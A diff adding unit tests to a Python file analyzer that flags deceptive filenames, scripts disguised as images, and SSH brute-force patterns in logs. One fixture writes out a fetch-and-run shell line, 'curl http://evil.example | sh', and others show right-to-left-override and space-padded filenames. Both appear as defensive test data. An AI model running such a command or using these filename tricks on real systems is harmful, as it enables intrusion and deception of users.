@@ -3,7 +3,7 @@ import os
 import tempfile
 import unittest
 
-from file_analyzer import analyze_file, shannon_entropy
+from file_analyzer import analyze_file, analyze_log, filename_tricks, shannon_entropy
 
 
 def make_file(name: str, content: bytes) -> str:
@@ -48,6 +48,39 @@ class TestAnalyzeFile(unittest.TestCase):
         try:
             r = analyze_file(p)
             self.assertTrue(any("Double extension" in n for n in r["notes"]))
+        finally:
+            os.unlink(p)
+
+    def test_rtlo_filename_is_red(self):
+        tricks = filename_tricks("invoice\u202efdp.exe")
+        self.assertTrue(any(points >= 50 for points, _ in tricks))
+
+    def test_spaces_before_extension_flagged(self):
+        tricks = filename_tricks("report.pdf          .exe")
+        self.assertTrue(tricks)
+
+    def test_script_disguised_as_image_is_red(self):
+        p = make_file("photo.jpg", b"#!/bin/sh\ncurl http://evil.example | sh\n")
+        try:
+            r = analyze_file(p)
+            self.assertTrue(any("disguised script" in n for n in r["notes"]))
+            self.assertTrue(r["verdict"].startswith("RED"))
+        finally:
+            os.unlink(p)
+
+    def test_log_mode_counts_failures_and_flags_bruteforce(self):
+        lines = []
+        for i in range(25):
+            lines.append(f"Jan  1 00:00:{i:02d} server sshd[1]: Failed password for root from 203.0.113.7 port 22")
+        lines.append('10.0.0.1 - - [01/Jan/2026:00:01:00 +0000] "GET / HTTP/1.1" 500 123')
+        lines.append('10.0.0.2 - - [01/Jan/2026:00:02:00 +0000] "GET /index HTTP/1.1" 200 456')
+        p = make_file("auth.log", ("\n".join(lines) + "\n").encode())
+        try:
+            r = analyze_log(p)
+            self.assertEqual(r["auth_failures"], 25)
+            self.assertEqual(r["server_errors"], 1)
+            self.assertEqual(r["top_fail_ips"][0], ("203.0.113.7", 25))
+            self.assertTrue(any("brute-force" in f for f in r["flags"]))
         finally:
             os.unlink(p)
 
